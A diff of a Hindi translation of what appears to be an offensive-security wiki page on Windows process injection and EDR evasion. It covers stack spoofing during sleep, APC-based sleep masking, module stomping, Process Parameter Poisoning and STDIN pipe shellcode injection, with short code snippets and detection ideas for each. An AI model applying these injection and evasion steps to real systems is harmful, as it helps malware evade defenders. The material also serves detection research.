+इससे ROP/JOP-शैली की स्लीप चेन “केवल गैर-CFG प्रक्रियाओं में काम करती है” से बदलकर `explorer.exe`, ब्राउज़रों, `svchost.exe` और `/guard:cf` के साथ कंपाइल किए गए अन्य एंडपॉइंट्स के लिए पुनः उपयोग योग्य प्रिमिटिव बन जाती हैं।
+
+### <span class="translation-source-anchor" id="cet-safe-stack-spoofing-for-sleeping-threads"></span>सोती हुई थ्रेड्स के लिए CET-सुरक्षित स्टैक स्पूफिंग
+
+पूरा `CONTEXT` बदलना शोर पैदा करता है और CET Shadow Stack सिस्टम पर विफल हो सकता है, क्योंकि स्पूफ़ किया गया `Rip` फिर भी हार्डवेयर शैडो स्टैक से मेल खाना चाहिए। स्लीप-मास्किंग का अधिक सुरक्षित पैटर्न यह है:<sup>[[30]](#references)</sup>
+
+- उसी प्रक्रिया में कोई दूसरी थ्रेड चुनें और `NtQueryInformationThread` के ज़रिए उसके `NT_TIB` / TEB स्टैक बाउंड्स (`StackBase`, `StackLimit`) पढ़ें।
+- मौजूदा थ्रेड के वास्तविक TEB/TIB का बैकअप लें।
+- `GetThreadContext` के साथ वास्तविक स्लीपिंग संदर्भ कैप्चर करें।
+- स्पूफ संदर्भ में **केवल** वास्तविक `Rip` कॉपी करें और स्पूफ किए गए `Rsp`/स्टैक स्थिति को जस का तस रखें।
+- स्लीप विंडो के दौरान, स्पूफ थ्रेड का `NT_TIB` मौजूदा TEB में कॉपी करें, ताकि स्टैक वॉकर किसी वैध स्टैक रेंज के भीतर अनवाइंड करें।
+- प्रतीक्षा पूरी होने के बाद, मूल TIB और थ्रेड संदर्भ पुनर्स्थापित करें।
+
+इससे CET-संगत इंस्ट्रक्शन पॉइंटर बना रहता है, जबकि उन EDR स्टैक वॉकरों को गुमराह किया जाता है जो अनवाइंड को सत्यापित करने के लिए TEB स्टैक मेटाडेटा पर भरोसा करते हैं।
+
+### <span class="translation-source-anchor" id="apc-based-alternative-kraken-mask"></span>APC-आधारित विकल्प: Kraken Mask
+
+यदि टाइमर-क्यू डिस्पैच पर बहुत आसानी से हस्ताक्षर की पहचान हो जाती है, तो वही स्लीप-एन्क्रिप्ट-स्पूफ-पुनर्स्थापना क्रम कतारबद्ध APC का उपयोग करके निलंबित सहायक थ्रेड से चलाया जा सकता है:<sup>[[27]](#references)</sup>
+
+- `NtTestAlert` को एंट्रीपॉइंट बनाकर एक सहायक थ्रेड बनाएँ।
+- `NtQueueApcThread` से तैयार `CONTEXT` फ़्रेम/APC कतारबद्ध करें और उन्हें `NtAlertResumeThread` से पूरा करें।
+- डिफ़ॉल्ट 64 KB थ्रेड स्टैक को समाप्त होने से बचाने के लिए, चेन की स्थिति सहायक स्टैक के बजाय हीप पर रखें।
+- शुरुआत के इवेंट को परमाणु रूप से सिग्नल करने और ब्लॉक होने के लिए `NtSignalAndWaitForSingleObject` का उपयोग करें।
+- TIB/संदर्भ पुनर्स्थापित करने से पहले मुख्य थ्रेड को निलंबित करें (`NtSuspendThread` → पुनर्स्थापित करें → `NtResumeThread`), ताकि उस रेस विंडो को कम किया जा सके जिसमें स्कैनर आधा-पुनर्स्थापित स्टैक पकड़ सकता है।
+
+यह वही RC4 मास्किंग और स्टैक-स्पूफिंग लक्ष्य बनाए रखते हुए `CreateTimerQueueTimer` + `NtContinue` हस्ताक्षर को सहायक-थ्रेड/APC हस्ताक्षर से बदल देता है।
+
+पता लगाने के अतिरिक्त विचार
+- स्लीप, प्रतीक्षा या APC डिस्पैच से ठीक पहले `NtSetInformationVirtualMemory` को `VmCfgCallTargetInformation` के साथ उपयोग करना।
+- `GetThreadContext`/`SetThreadContext` को `WaitForSingleObject(Ex)`, `NtWaitForSingleObject`, `NtSignalAndWaitForSingleObject` या `ConnectNamedPipe` के आसपास लपेटना।
+- `NtQueryInformationThread` के बाद मौजूदा थ्रेड की TEB/TIB स्टैक सीमाओं में सीधे राइट करना।
+- ऐसी `NtQueueApcThread`/`NtAlertResumeThread` चेन, जो अप्रत्यक्ष रूप से `SystemFunction032`, `VirtualProtect` या सेक्शन-अनुमति पुनर्स्थापना सहायक तक पहुँचती हैं।
+- सिग्नेचर किए गए मॉड्यूल के भीतर डिस्पैच पिवट के रूप में `FF 23` (`jmp [rbx]`) या `FF E7` (`jmp rdi`) जैसे छोटे गैजेट हस्ताक्षरों का बार-बार उपयोग।
+
+
+## <span class="translation-source-anchor" id="precision-module-stomping"></span>प्रिसीजन मॉड्यूल स्टॉम्पिंग
+
+मॉड्यूल स्टॉम्पिंग, स्पष्ट निजी एक्ज़िक्यूटेबल मेमोरी आवंटित करने या कोई नई बलि DLL लोड करने के बजाय, **लक्ष्य प्रक्रिया के भीतर पहले से मैप किए गए DLL के `.text` सेक्शन से पेलोड चलाती है**। ओवरराइट लक्ष्य एक **लोड की गई, डिस्क-समर्थित इमेज** होनी चाहिए, जिसका कोड स्पेस उन कोड पाथ को दूषित किए बिना पेलोड समा सके जिनकी प्रक्रिया को अब भी आवश्यकता है।<sup>[[1]](#references)[[2]](#references)</sup>
+
+### <span class="translation-source-anchor" id="reliable-target-selection"></span>विश्वसनीय लक्ष्य चयन
+
+`uxtheme.dll` या `comctl32.dll` जैसे आम मॉड्यूल पर भोलेपन से स्टॉम्पिंग करना अविश्वसनीय है: DLL संभव है कि रिमोट प्रक्रिया में लोड न हो, और बहुत छोटा कोड क्षेत्र प्रक्रिया को क्रैश कर देगा। अधिक विश्वसनीय कार्यप्रवाह यह है:
+
+1. लक्ष्य प्रक्रिया के मॉड्यूल की सूची बनाएँ और पहले से लोड किए गए DLL की **केवल नामों वाली शामिल-सूची** रखें।
+2. पहले पेलोड बनाएँ और उसका **सटीक बाइट आकार** दर्ज करें।
+3. डिस्क पर संभावित DLL स्कैन करें और PE सेक्शन **`.text` `Misc_VirtualSize`** की तुलना पेलोड के आकार से करें। यह फ़ाइल के आकार से अधिक महत्वपूर्ण है, क्योंकि यह निष्पादन योग्य सेक्शन का आकार दर्शाता है **जब उसे मेमोरी में मैप किया जाता है**।
+4. **एक्सपोर्ट एड्रेस टेबल (EAT)** को पार्स करें और स्टॉम्प की शुरुआत का ऑफ़सेट चुनने के लिए किसी एक्सपोर्ट किए गए फ़ंक्शन का RVA चुनें।
+5. **प्रभाव-क्षेत्र** की गणना करें: यदि पेलोड चुने गए फ़ंक्शन की सीमा से बड़ा है, तो वह मेमोरी में उसके बाद व्यवस्थित आस-पास के एक्सपोर्ट को ओवरराइट कर देगा।
+
+आम तौर पर उपयोग में देखे जाने वाले रिकॉन/चयन हेल्पर:
 
 ```cmd
 list-process-dlls.exe -p <PID> -n -o c:\payloads\modules.txt
@@ -1373,51 +1373,51 @@ python dump-exports.py -f <dll_path>
 python blast-radius.py -f <dll_path> -fnc <export_name> -s <payload_size>
 ```
 
-Operational notes
-- `LoadLibrary`/unexpected image loads की telemetry से बचने के लिए remote process में **पहले से loaded** DLLs को प्राथमिकता दें।
-- ऐसे exports को प्राथमिकता दें जिन्हें target application शायद ही कभी execute करता हो; अन्यथा thread creation से पहले या बाद में सामान्य code paths stomped bytes तक पहुँच सकते हैं।
-- बड़े implants के लिए अक्सर shellcode embedding को string literal से **byte-array/braced initializer** में बदलना पड़ता है, ताकि injector source में पूरा buffer सही तरह से दर्शाया जा सके।
+ऑपरेशनल नोट्स
+- रिमोट प्रक्रिया में **पहले से लोड** DLL को प्राथमिकता दें, ताकि `LoadLibrary`/अनपेक्षित इमेज लोड से जुड़ी टेलीमेट्री से बचा जा सके।
+- ऐसे एक्सपोर्ट चुनें जिन्हें लक्ष्य एप्लिकेशन शायद ही कभी चलाता हो; अन्यथा, थ्रेड बनने से पहले या बाद में सामान्य कोड पथ स्टॉम्प किए गए बाइट तक पहुँच सकते हैं।
+- बड़े इम्प्लांट में अक्सर शेलकोड एम्बेड करने का तरीका स्ट्रिंग लिटरल से बदलकर **बाइट-अरे/ब्रेस्ड इनिशियलाइज़र** करना पड़ता है, ताकि इंजेक्टर स्रोत में पूरा बफ़र सही तरह से दर्शाया जा सके।
 
-Detection ideas
-- अधिक सामान्य private RWX/RX allocations के बजाय **image-backed executable pages** (`MEM_IMAGE`, `PAGE_EXECUTE*`) में remote writes।
-- ऐसे export entry points जिनके in-memory bytes अब disk पर मौजूद backing file से मेल नहीं खाते।
-- ऐसे remote threads या context pivots जो किसी legitimate DLL export के भीतर execution शुरू करते हैं, जिसके शुरुआती bytes हाल ही में संशोधित किए गए हों।
-- DLL `.text` pages पर `VirtualProtect(Ex)` / `WriteProcessMemory` के संदिग्ध sequences, जिनके बाद thread creation हो।
+पता लगाने के तरीके
+- अधिक प्रचलित निजी RWX/RX आवंटनों के बजाय **इमेज-समर्थित निष्पादन योग्य पेजों** (`MEM_IMAGE`, `PAGE_EXECUTE*`) में रिमोट राइट।
+- ऐसे एक्सपोर्ट एंट्री पॉइंट जिनके मेमोरी में मौजूद बाइट अब डिस्क पर मौजूद बैकिंग फ़ाइल से मेल नहीं खाते।
+- ऐसे रिमोट थ्रेड या कॉन्टेक्स्ट पिवट, जिनका निष्पादन किसी वैध DLL एक्सपोर्ट के भीतर शुरू होता है और जिसके शुरुआती बाइट हाल ही में बदले गए हों।
+- DLL `.text` पेजों पर संदिग्ध `VirtualProtect(Ex)` / `WriteProcessMemory` क्रम, जिसके बाद थ्रेड बनाया जाता है।
 
-## Process Parameter Poisoning (P3)
+## <span class="translation-source-anchor" id="process-parameter-poisoning-p3"></span>प्रोसेस पैरामीटर पॉइज़निंग (P3)
 
-Process Parameter Poisoning (P3) एक **process-injection / EDR-evasion** technique है, जो classic remote write path (`VirtualAllocEx` + `WriteProcessMemory`) से बचती है। पहले से चल रहे target में bytes copy करने के बजाय, यह इस तथ्य का दुरुपयोग करती है कि Windows **चुने हुए `CreateProcessW` startup parameters को child process में copy करता है** और उन्हें `PEB->ProcessParameters` (`RTL_USER_PROCESS_PARAMETERS`) के अंदर रखता है।<sup>[[28]](#references)[[29]](#references)</sup>
+प्रोसेस पैरामीटर पॉइज़निंग (P3), **प्रोसेस-इंजेक्शन / EDR-चकमा** देने की एक तकनीक है, जो पारंपरिक रिमोट राइट पथ (`VirtualAllocEx` + `WriteProcessMemory`) से बचती है। पहले से चल रहे लक्ष्य में बाइट कॉपी करने के बजाय, यह इस तथ्य का दुरुपयोग करती है कि Windows **चयनित `CreateProcessW` स्टार्टअप पैरामीटर को चाइल्ड प्रोसेस में कॉपी करता है** और उन्हें `PEB->ProcessParameters` के भीतर संग्रहीत करता है। (`RTL_USER_PROCESS_PARAMETERS`).<sup>[[28]](#references)[[29]](#references)</sup>
 
-### `CreateProcessW` द्वारा कॉपी किए जाने वाले Poisonable carriers
+### <span class="translation-source-anchor" id="poisonable-carriers-copied-by-createprocessw"></span>`CreateProcessW` द्वारा कॉपी किए जाने वाले पॉइज़न किए जा सकने वाले कैरियर
 
-उपयोगी carriers हैं:
+उपयोगी कैरियर हैं:
 
 - `lpCommandLine` → `RTL_USER_PROCESS_PARAMETERS.CommandLine`
 - `lpEnvironment` (`CREATE_UNICODE_ENVIRONMENT` के साथ) → `RTL_USER_PROCESS_PARAMETERS.Environment`
 - `STARTUPINFO.lpReserved` → `RTL_USER_PROCESS_PARAMETERS.ShellInfo`
 
-व्यावहारिक carrier सीमाएँ:
+कैरियर के लिए व्यावहारिक सीमाएँ:
 
-- `lpCommandLine` को `CreateProcessW` के लिए **writable memory** की ओर point करना चाहिए, और इसकी सीमा null terminator सहित **32,767 Unicode characters** है।
-- `lpEnvironment` successive `NAME=VALUE\0` strings वाला Unicode environment block होना चाहिए, जिसके अंत में एक अतिरिक्त `\0` हो।
-- `lpReserved` आधिकारिक तौर पर reserved है, इसलिए `ShellInfo` mapping को स्थिर documented contract के बजाय implementation detail मानना चाहिए।
+- `lpCommandLine` को `CreateProcessW` के लिए **लिखने योग्य मेमोरी** की ओर संकेत करना चाहिए, और इसकी सीमा null terminator सहित **32,767 Unicode वर्ण** है।
+- `lpEnvironment` एक Unicode एनवायरनमेंट ब्लॉक होना चाहिए, जिसमें लगातार `NAME=VALUE\0` स्ट्रिंग हों और अंत में एक अतिरिक्त `\0` हो।
+- `lpReserved` आधिकारिक रूप से आरक्षित है, इसलिए `ShellInfo` मैपिंग को स्थिर, दस्तावेज़ीकृत अनुबंध के बजाय कार्यान्वयन का विवरण माना जाना चाहिए।
 
-इससे सामान्य process creation **payload-transfer primitive** बन जाता है। Operator attacker-controlled startup data के साथ child process बनाता है और Windows को cross-process copy करने देता है।
+इससे सामान्य प्रक्रिया निर्माण **पेलोड-स्थानांतरण प्रिमिटिव** बन जाता है। ऑपरेटर हमलावर-नियंत्रित स्टार्टअप डेटा के साथ चाइल्ड प्रक्रिया बनाता है और Windows को क्रॉस-प्रोसेस कॉपी करने देता है।
 
-### Remote write APIs के बिना Remote lookup flow
+### <span class="translation-source-anchor" id="remote-lookup-flow-without-remote-write-apis"></span>रिमोट राइट API के बिना रिमोट लुकअप प्रवाह
 
-Child बनने के बाद, **read-only** primitives से कॉपी किए गए buffer का पता लगाएँ:
+चाइल्ड बनने के बाद, कॉपी किए गए बफ़र का पता लगाने के लिए **केवल-पढ़ने वाले** प्रिमिटिव का उपयोग करें:
 
 1. `NtQueryInformationProcess(ProcessBasicInformation)` → `PROCESS_BASIC_INFORMATION.PebBaseAddress` प्राप्त करें
-2. Remote `PEB` पढ़ें
-3. `PEB.ProcessParameters` को follow करें
+2. रिमोट `PEB` पढ़ें
+3. `PEB.ProcessParameters` तक जाएँ
 4. `RTL_USER_PROCESS_PARAMETERS` पढ़ें
-5. चुने हुए pointer का उपयोग करें:
+5. चुने हुए पॉइंटर का उपयोग करें:
    - `parameters.CommandLine.Buffer`
    - `parameters.Environment`
    - `parameters.ShellInfo.Buffer`
 
-न्यूनतम flow:
+न्यूनतम प्रवाह:
 
 ```c
 NtQueryInformationProcess(hProcess, ProcessBasicInformation, &pbi, sizeof(pbi), &retLen);
@@ -1426,29 +1426,29 @@ NtReadVirtualMemoryEx(hProcess, peb.ProcessParameters, &params, sizeof(params), 
 // params.CommandLine.Buffer / params.Environment / params.ShellInfo.Buffer
 ```
 
-### कॉपी किए गए parameter buffer को execute करना
+### <span class="translation-source-anchor" id="executing-the-copied-parameter-buffer"></span>कॉपी किए गए पैरामीटर बफ़र को निष्पादित करना
 
-कॉपी किया गया parameter region आम तौर पर `RW` होता है, executable नहीं। एक सामान्य P3 chain यह है:
+कॉपी किया गया पैरामीटर क्षेत्र आमतौर पर `RW` होता है, निष्पादन योग्य नहीं। एक सामान्य P3 चेन यह है:
 
-1. Process को सामान्य तरीके से बनाएँ (suspended नहीं)
-2. `NtProtectVirtualMemory` / `VirtualProtectEx` से चुने गए parameter page को executable बनाएँ
-3. `PROCESS_INFORMATION` में पहले से लौटाए गए main thread handle का फिर से उपयोग करें
-4. `NtSetContextThread` (`CONTEXT_CONTROL`, `RIP` को overwrite करें) से execution redirect करें
+1. प्रक्रिया सामान्य रूप से बनाएँ (निलंबित अवस्था में नहीं)
+2. `NtProtectVirtualMemory` / `VirtualProtectEx` से चुने गए पैरामीटर पेज को निष्पादन योग्य बनाएँ
+3. `PROCESS_INFORMATION` में पहले से लौटाए गए मुख्य थ्रेड हैंडल का पुनः उपयोग करें
+4. `NtSetContextThread` से निष्पादन को रीडायरेक्ट करें (`CONTEXT_CONTROL`, `RIP` को ओवरराइट करें)
 
-Classic thread hijacking workflows के विपरीत, इसके लिए `SuspendThread` / `ResumeThread` की **ज़रूरत नहीं होती**; लौटाए गए main thread handle पर सीधे context बदला जा सकता है।
+क्लासिक थ्रेड हाईजैकिंग वर्कफ़्लो के विपरीत, इसके लिए **आवश्यक नहीं है** कि `SuspendThread` / `ResumeThread` का उपयोग किया जाए; लौटाए गए मुख्य थ्रेड हैंडल पर सीधे कॉन्टेक्स्ट बदला जा सकता है।
 
-इससे injection के लिए आम तौर पर monitor की जाने वाली कई APIs से बचा जा सकता है:
+इससे इंजेक्शन के लिए आमतौर पर मॉनिटर किए जाने वाले कई API से बचा जा सकता है:
 
 - `VirtualAllocEx` / `NtAllocateVirtualMemory(Ex)`
 - `WriteProcessMemory` / `NtWriteVirtualMemory`
 - `CreateRemoteThread` / `NtCreateThreadEx`
 - अक्सर `SuspendThread` / `ResumeThread` से भी
 
-### Null-byte की सीमा और staged shellcode
+### <span class="translation-source-anchor" id="null-byte-limitation-and-staged-shellcode"></span>नल-बाइट की सीमा और चरणबद्ध शेलकोड
 
-तीनों carriers **string या string-जैसे data** होते हैं, इसलिए `0x00` वाला raw payload transfer के दौरान truncate हो जाता है। इसका एक व्यावहारिक उपाय है ऐसा **null-free first stage** जो runtime पर constants को फिर से बनाए और फिर कोई भी arbitrary second stage load करे।
+तीनों कैरियर **स्ट्रिंग या स्ट्रिंग-जैसे डेटा** हैं, इसलिए `0x00` वाला कच्चा पेलोड स्थानांतरण के दौरान कट जाता है। एक व्यावहारिक उपाय **नल-मुक्त पहला चरण** है, जो रनटाइम पर कॉन्स्टेंट दोबारा बनाता है और फिर कोई भी दूसरा चरण लोड करता है।
 
-एक सरल pattern XOR-आधारित constant synthesis है:
+एक सरल पैटर्न XOR-आधारित कॉन्स्टेंट संश्लेषण है:
 
 ```asm
 mov rax, XOR_A
@@ -1456,82 +1456,82 @@ mov r15, XOR_B
 xor rax, r15 ; result = desired value, without embedding 0x00 bytes
 ```
 
-इससे first stage transported parameter में null bytes embed किए बिना stack strings, API arguments, DLL paths या second-stage shellcode loader बना सकता है।
+इससे पहला चरण ट्रांसपोर्ट किए गए पैरामीटर में नल बाइट एम्बेड किए बिना स्टैक स्ट्रिंग, API आर्ग्युमेंट, DLL पाथ या दूसरे चरण का शेलकोड लोडर बना सकता है।
 
-### First stage से stack-based API calls
+### <span class="translation-source-anchor" id="stack-based-api-calls-from-the-first-stage"></span>पहले चरण से स्टैक-आधारित API कॉल
 
-जब first stage को `LoadLibraryA` जैसे APIs call करने हों, तो यह:
+जब पहले चरण को `LoadLibraryA` जैसे API कॉल करने हों, तो वह:
 
-- target stack पर string/buffer push कर सकता है
-- **32-byte x64 shadow space** reserve कर सकता है
-- `RCX`, `RDX`, `R8`, `R9` को constants या `RSP`-relative pointers पर set कर सकता है
-- call से पहले `RSP` को **16-byte aligned** रख सकता है
+- टार्गेट स्टैक पर स्ट्रिंग/बफ़र पुश कर सकता है
+- **32-बाइट x64 शैडो स्पेस** आरक्षित कर सकता है
+- `RCX`, `RDX`, `R8`, `R9` को कॉन्स्टेंट या `RSP`-सापेक्ष पॉइंटर पर सेट कर सकता है
+- कॉल से पहले `RSP` को **16-बाइट संरेखित** रख सकता है
 
-इसके बाद second stage को stack से `PAGE_READWRITE` allocation में copy किया जा सकता है, `VirtualProtect` से `PAGE_EXECUTE_READ` में बदला जा सकता है और उस पर jump किया जा सकता है—इससे सीधे RWX allocation से बचा जा सकता है।
+इसके बाद दूसरा चरण स्टैक से `PAGE_READWRITE` आवंटन में कॉपी किया जा सकता है, `VirtualProtect` से उसे `PAGE_EXECUTE_READ` में बदला जा सकता है और फिर उस पर जंप किया जा सकता है—इस तरह सीधे RWX आवंटन से बचा जा सकता है।
 
-### Detection ideas
+### <span class="translation-source-anchor" id="detection-ideas"></span>पता लगाने के तरीके
 
-लेखकों द्वारा बताए गए अच्छे hunting अवसर:
+लेखकों द्वारा बताए गए अच्छे जाँच अवसर:
 
-- `VirtualProtectEx` / `NtProtectVirtualMemory` द्वारा **process-parameter pages को executable बनाना**
-- उस protection change के बाद `SetThreadContext` / `NtSetContextThread का इस्तेमाल`
-- `PEB` और फिर `RTL_USER_PROCESS_PARAMETERS` की remote reads
-- process creation के दौरान असामान्य रूप से लंबे / high-entropy `lpCommandLine`, `lpEnvironment` या `STARTUPINFO.lpReserved` values
+- `VirtualProtectEx` / `NtProtectVirtualMemory` द्वारा **प्रोसेस-पैरामीटर पेजों को एक्ज़ीक्यूटेबल बनाना**
+- उस सुरक्षा बदलाव के बाद `SetThreadContext` / `NtSetContextThread` का इस्तेमाल
+- `PEB` को रिमोट तरीके से पढ़ना और फिर `RTL_USER_PROCESS_PARAMETERS` को पढ़ना
+- प्रोसेस निर्माण के दौरान असामान्य रूप से लंबे / उच्च-एंट्रॉपी वाले `lpCommandLine`, `lpEnvironment`, या `STARTUPINFO.lpReserved` मान
 
-### Notes
+### <span class="translation-source-anchor" id="notes"></span>टिप्पणियाँ
 
-- P3 एक **cross-process transfer trick** है, अपने आप में पूर्ण execution primitive नहीं: copy किए गए parameter को अब भी execute permission change और execution redirection method की ज़रूरत होती है।
-- लेखकों ने `RtlCreateProcessReflection` / Dirty Vanity पर विचार किया, लेकिन इसे अस्वीकार कर दिया क्योंकि यह internally `NtWriteVirtualMemory` और `NtCreateThreadEx` जैसे संदिग्ध primitives तक पहुँचता है।
+- P3 एक **क्रॉस-प्रोसेस ट्रांसफ़र तरकीब** है, अपने आप में पूर्ण एक्ज़ीक्यूशन प्रिमिटिव नहीं: कॉपी किए गए पैरामीटर के लिए अब भी एक्ज़ीक्यूट अनुमति में बदलाव और एक्ज़ीक्यूशन को रीडायरेक्ट करने का तरीका ज़रूरी है।
+- लेखकों ने `RtlCreateProcessReflection` / Dirty Vanity पर विचार किया, लेकिन इसे अस्वीकार कर दिया, क्योंकि यह आंतरिक रूप से `NtWriteVirtualMemory` और `NtCreateThreadEx` जैसे संदिग्ध प्रिमिटिव तक पहुँचता है।
 
-Thread descriptions के ज़रिए किसी **मौजूदा** Windows process में payload delivery और फिर waiting-thread return-address hijacking के लिए, [Thread Name-Calling and Waiting Thread Hijacking](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md) देखें।
+थ्रेड विवरणों के ज़रिए किसी **मौजूदा** Windows प्रोसेस में पेलोड पहुँचाने और फिर प्रतीक्षारत थ्रेड के रिटर्न एड्रेस को हाईजैक करने के लिए, [थ्रेड नेम-कॉलिंग और प्रतीक्षारत थ्रेड हाईजैकिंग](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md) देखें।
 
-## Console STDIN pipe injection
+## <span class="translation-source-anchor" id="console-stdin-pipe-injection"></span>कंसोल STDIN पाइप इंजेक्शन
 
-एक interactive console child को **payload-transfer primitive** के रूप में भी इस्तेमाल किया जा सकता है। Injector child के standard input को pipe पर redirect करता है और marker के बाद shellcode भेजता है। Console program द्वारा data को अपनी private memory में पढ़ लेने के बाद, injector उस buffer को ढूँढ़ता है, उसे executable बनाता है और child thread को उस पर redirect करता है। इससे `VirtualAllocEx` और `WriteProcessMemory` से बचा जा सकता है, लेकिन यह अब भी process injection है, general EDR bypass नहीं।<sup>[[41]](#references)</sup>
+इंटरैक्टिव कंसोल चाइल्ड को **पेलोड-ट्रांसफ़र प्रिमिटिव** के रूप में भी इस्तेमाल किया जा सकता है। इंजेक्टर चाइल्ड के स्टैंडर्ड इनपुट को पाइप पर रीडायरेक्ट करता है और एक मार्कर के बाद शेलकोड भेजता है। कंसोल प्रोग्राम द्वारा डेटा को अपनी निजी मेमोरी में पढ़ लेने के बाद, इंजेक्टर उस बफ़र को ढूँढ़ता है, उसे एक्ज़ीक्यूटेबल बनाता है और चाइल्ड थ्रेड को उस पर रीडायरेक्ट करता है। इससे `VirtualAllocEx` और `WriteProcessMemory` से बचा जाता है, लेकिन यह अब भी प्रोसेस इंजेक्शन है, कोई सामान्य EDR बाईपास नहीं।<sup>[[41]](#references)</sup>
 
-"named-pipe" विवरण के बावजूद, reference implementation `CreatePipe` call करता है, जो **anonymous pipe** बनाता है। Windows internally anonymous pipes को uniquely named pipe objects के रूप में implement करता है, लेकिन PoC न तो `\\.\pipe\<name>` path चुनता है और न ही `CreateNamedPipe` call करता है। यह default security descriptor के साथ inheritable handles बनाता है, read handle को `STARTUPINFO.hStdInput` में रखता है, `STARTF_USESTDHANDLES` set करता है और handle inheritance enabled करके नया child launch करता है। इसलिए यह PoC दिए गए console executable को launch करता है; यह अपने pipe को किसी मौजूदा process से attach नहीं करता।<sup>[[41]](#references)[[42]](#references)[[43]](#references)</sup>
+"नेम्ड-पाइप" कहे जाने के बावजूद, संदर्भ कार्यान्वयन `CreatePipe` को कॉल करता है, जो एक **अनाम पाइप** बनाता है। Windows आंतरिक रूप से अनाम पाइपों को विशिष्ट नाम वाले पाइप ऑब्जेक्ट के ज़रिए लागू करता है, लेकिन PoC न तो कोई `\\.\pipe\<name>` पाथ चुनता है और न ही `CreateNamedPipe` को कॉल करता है। यह डिफ़ॉल्ट सुरक्षा डिस्क्रिप्टर के साथ इनहेरिट किए जा सकने वाले हैंडल बनाता है, रीड हैंडल को `STARTUPINFO.hStdInput` में रखता है, `STARTF_USESTDHANDLES` सेट करता है और हैंडल इनहेरिटेंस सक्षम करके नया चाइल्ड लॉन्च करता है। इसलिए, यह PoC दिए गए कंसोल एक्ज़ीक्यूटेबल को लॉन्च करता है; यह उसकी पाइप को किसी मौजूदा प्रोसेस से नहीं जोड़ता।<sup>[[41]](#references)[[42]](#references)[[43]](#references)</sup>
 
-### Reference workflow
+### <span class="translation-source-anchor" id="reference-workflow"></span>संदर्भ वर्कफ़्लो
 
-Implementation यह chain इस्तेमाल करता है:<sup>[[41]](#references)</sup>
+इम्प्लीमेंटेशन में निम्नलिखित क्रम का उपयोग होता है:<sup>[[41]](#references)</sup>
 
-1. Child के `STDIN` और `STDOUT` के लिए anonymous pipe pairs बनाएँ। Parent-side के दोनों handles से inheritance clear करें और process creation के बाद parent में child-side duplicates बंद करें।
-2. `CREATE_NEW_CONSOLE` के साथ `netsh.exe` या `nslookup.exe` जैसे interactive executable को launch करें। Child redirected standard handles inherit करता है।
-3. Parent-side `STDIN` handle के ज़रिए `WriteFile` से पूरा binary `rawData` array भेजें। Console program bytes consume करता है और अपनी private committed regions में से किसी एक में एक copy छोड़ता है।
-4. `VirtualQueryEx` से child के address space को walk करें, `ReadProcessMemory` से candidate `MEM_PRIVATE` regions पढ़ें और `rawData` की शुरुआत में marker खोजें।
-5. `VirtualProtectEx` से मिले हुए buffer को `PAGE_EXECUTE_READWRITE` में बदलें।
-6. Main thread पहचानें, उसे suspend करें, `NtSetContextThread` से `RIP` को `found_address + 0x19` पर set करें और उसे resume करें।
+1. चाइल्ड के `STDIN` और `STDOUT` के लिए अनाम पाइप-पेयर बनाएँ। पैरेंट-साइड के दोनों हैंडल से इनहेरिटेंस हटाएँ और प्रोसेस बनाने के बाद पैरेंट में चाइल्ड-साइड की डुप्लिकेट प्रतियाँ बंद कर दें।
+2. `CREATE_NEW_CONSOLE` के साथ `netsh.exe` या `nslookup.exe` जैसे इंटरैक्टिव एक्ज़ीक्यूटेबल को लॉन्च करें। चाइल्ड रीडायरेक्ट किए गए मानक हैंडल इनहेरिट करता है।
+3. पैरेंट-साइड `STDIN` हैंडल के ज़रिए `WriteFile` का उपयोग करके पूरा बाइनरी `rawData` ऐरे भेजें। कंसोल प्रोग्राम बाइट्स पढ़ता है और उनकी एक प्रति अपने निजी कमिट किए गए क्षेत्रों में से किसी एक में रखता है।
+4. चाइल्ड का एड्रेस स्पेस `VirtualQueryEx` से देखें, संभावित `MEM_PRIVATE` क्षेत्रों को `ReadProcessMemory` से पढ़ें, और `rawData` की शुरुआत में मौजूद मार्कर खोजें।
+5. पता लगाए गए बफ़र की सुरक्षा को `VirtualProtectEx` से `PAGE_EXECUTE_READWRITE` में बदलें।
+6. मुख्य थ्रेड की पहचान करें, उसे सस्पेंड करें, `NtSetContextThread` से `found_address + 0x19` को `RIP` में सेट करें और उसे फिर से शुरू करें।
 
 ```powershell
 InjectSetConsole.exe C:\Windows\System32\netsh.exe
 ```
 
-दिया गया implementation x64-specific है: यह `CONTEXT.Rip` को संशोधित करता है, और इसमें embedded payload x64 shellcode है। `rawData` की शुरुआत 25-byte marker से होती है, इसलिए executable bytes hexadecimal offset `0x19` से शुरू होते हैं। Payload बदलते समय इस layout को बनाए रखें, या marker, search vector, array size और execution offset—सभी को एक साथ अपडेट करें। Source comments में `0x0A`, `0x0D` और `0x1A` को bad characters भी बताया गया है। यह workflow child का token या privileges नहीं बदलता।<sup>[[41]](#references)</sup>
+दिया गया इम्प्लीमेंटेशन केवल x64 के लिए है: यह `CONTEXT.Rip` में बदलाव करता है और इसमें एम्बेड किया गया पेलोड x64 शेलकोड है। `rawData` की शुरुआत में 25-बाइट का मार्कर है, इसलिए एक्ज़ीक्यूटेबल बाइट्स हेक्साडेसिमल ऑफ़सेट `0x19` से शुरू होते हैं। पेलोड बदलते समय, इस लेआउट को बनाए रखें या मार्कर, सर्च वेक्टर, ऐरे का आकार और एक्ज़ीक्यूशन ऑफ़सेट—इन सभी को साथ-साथ अपडेट करें। सोर्स टिप्पणियों में `0x0A`, `0x0D` और `0x1A` को भी निषिद्ध वर्ण बताया गया है। यह वर्कफ़्लो चाइल्ड के टोकन या विशेषाधिकारों में बदलाव नहीं करता।<sup>[[41]](#references)</sup>
 
-छोटे native helpers और payload compilation patterns के लिए, [Windows C Payloads](windows-local-privilege-escalation/windows-c-payloads.md) देखें।
+छोटे नेटिव हेल्पर और पेलोड कंपाइलेशन पैटर्न के लिए [Windows C Payloads](windows-local-privilege-escalation/windows-c-payloads.md) देखें।
 
-## Shellcode के बिना thread-pool callback DLL injection (DLLParty)
+## <span class="translation-source-anchor" id="thread-pool-callback-dll-injection-without-shellcode-dllparty"></span>शेलकोड के बिना थ्रेड-पूल कॉलबैक DLL इंजेक्शन (DLLParty)
 
